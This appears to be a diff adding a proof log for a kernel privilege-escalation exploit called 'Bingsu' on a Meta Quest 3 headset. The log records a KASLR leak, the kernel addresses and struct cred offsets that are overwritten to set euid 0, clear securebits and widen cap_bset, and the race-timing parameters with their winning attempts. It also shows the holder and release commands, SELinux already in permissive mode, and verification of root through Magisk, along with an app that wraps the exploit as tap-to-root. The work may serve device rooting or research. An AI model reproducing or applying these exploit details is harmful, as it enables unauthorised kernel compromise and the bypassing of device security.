@@ -1,0 +1,111 @@
+Bingsu root proof - boot 44eac3d4 (full three-field fast path)
+================================================================
+
+Device:   Meta Quest 3, serial REDACTED (eureka)
+Kernel:   5.10.252-g3da587732ff5
+Boot ID:  44eac3d4-d9d1-47b4-ad09-a3359150fd0c
+Date:     2026-12-14, ~18:00 PST
+Result:   real uid=0 with full capabilities on the running boot, obtained by
+          the Bingsu runtime-only primitive. No partition was formatted,
+          flashed, remounted or written.
+
+KASLR
+-----
+filterprobe2 WARN leak: x28 = 0xffffffd8afce1d38
+_ctype base:             0xffffffc009ee1d38
+slide:                   0x18a5e00000
+stub15:                  0xffffffd8af2400c0
+selinux_state:           0xffffffd8b07531d8
+
+SELinux
+-------
+This boot was already Permissive from an earlier SELinux gate win on the same
+boot (evidence/boot_44eac3d4_selinux_win.log, try 10, send_us=302.6 gate=1).
+/sys/fs/selinux/enforce = 0. The chain re-checks getenforce before writing.
+
+Holder
+------
+cd /data/local/tmp; rm -f bingsu_go
+nohup ./bingsu_hold_fast 219 /data/local/tmp/bingsu_go \
+      /data/local/tmp/bingsu_payload.sh fast > hold6.out 2>&1 &
+
+Bingsu hold pid=6748 uid=2000 euid=2000 id=219 ...
+BINGSU_CRED=0xffffff878397c480 site=0xffffffd8ae00b370 pid=6748
+
+Targets (struct cred offsets on 5.10.252-g3da587732ff5):
+euid        = cred + 0x14 = 0xffffff878397c494   2000 -> 0
+securebits  = cred + 0x24 = 0xffffff878397c4a4   47   -> 0
+cap_bset    = cred + 0x40 = 0xffffff878397c4c0   0xc0 -> 0xffffffff
+
+Fast-path gates (spin=150 us, BINGSU_EARLY_RETRY=300)
+-----------------------------------------------------
+euid:       won attempt 2 (after spin=50 x8 and spin=100 x8 did not purge)
+  [1] ooo=1 after=1 rmem=0 backlog=0 vl=0 ql=0 l=1 v=1 inflight=1
+      send_us=553.9 gate=1 t(m0=88.8 m1=96.0 c1=181.2 v1=220.0 done=554.0
+      ce=115 est_v=187.2 est_q=221.1 rmem_us=1 retry=0)
+  /proc/6748/status: Uid: 2000 0 2000 2000
+
+securebits: won attempt 8
+  [1] ooo=1 after=1 rmem=0 backlog=0 vl=0 ql=0 l=1 v=1 inflight=1
+      send_us=581.6 gate=1 t(m0=88.1 m1=95.2 c1=183.8 v1=221.0 done=581.7
+      ce=115 est_v=190.1 est_q=222.2 rmem_us=1 retry=0)
+  /data/local/tmp/bingsu_securebits -> 0
+
+cap_bset:   won attempt 7 (raw 0xc0 - 0xc1 -> 0xffffffff, no double subtract)
+  [1] ooo=1 after=1 rmem=0 backlog=0 vl=0 ql=0 l=1 v=1 inflight=1
+      send_us=638.0 gate=1 t(m0=88.2 m1=94.9 c1=186.2 v1=223.1 done=638.2
+      ce=115 est_v=192.1 est_q=224.4 rmem_us=0 retry=0)
+  /proc/6748/status: CapBnd: 00000000ffffffff
+
+Release
+-------
+touch /data/local/tmp/bingsu_go
+
+BINGSU_ROOT_OK
+EXEC asuid payload=/data/local/tmp/bingsu_payload.sh
+BINGSU_PAYLOAD_START Mon Dec 14 18:00:35 PST 2026
+--- lantern session ---
+SESSION_RC=0
+BINGSU_PAYLOAD_DONE rc=0
+
+Verification (on-device, after release)
+---------------------------------------
+$ su -c id
+uid=0(root) gid=0(root) groups=0(root) context=u:r:magisk:s0
+
+$ pidof magiskd
+12835
+
+$ cat /proc/sys/kernel/random/boot_id
+44eac3d4-d9d1-47b4-ad09-a3359150fd0c
+
+Capabilities of the released payload (hold6.out):
+CapPrm: 00000000ffffffff
+CapEff: 00000000ffffffff
+CapBnd: 00000000ffffffff
+
+session.log:
+root_backend=magisk
+magisk_policies=count(*)=63
+app_uid_su_link=0
+SESSION_DONE
+
+App verification (HorizonX 1.2, versionCode 7)
+----------------------------------------------
+APK rebuilt from this tree and installed in place (upgrade from 1.1).
+Root screen after launch: "Rooted" - "uid 0 - magiskd 12835 - Permissive".
+See app_root_screen.jpg, app_root_screen.xml and app_verification.txt.
+The app deliberately skips the exploit when root already answers, so a real
+tap-to-root timing needs the next fresh boot.
+
+Timeline
+--------
+Fresh holder launched ~17:58:55 PST; payload start 18:00:35 PST; su verified
+seconds later. That is ~100 s from holder launch to root, including a dead-end
+spin=50 sweep. The three winning gates used spin=150.
+
+Runtime only
+------------
+No partition was formatted, flashed, remounted or written. The only changes
+were the live cred fields, the SELinux runtime state and the Magisk payload's
+runtime files under /data and tmpfs.
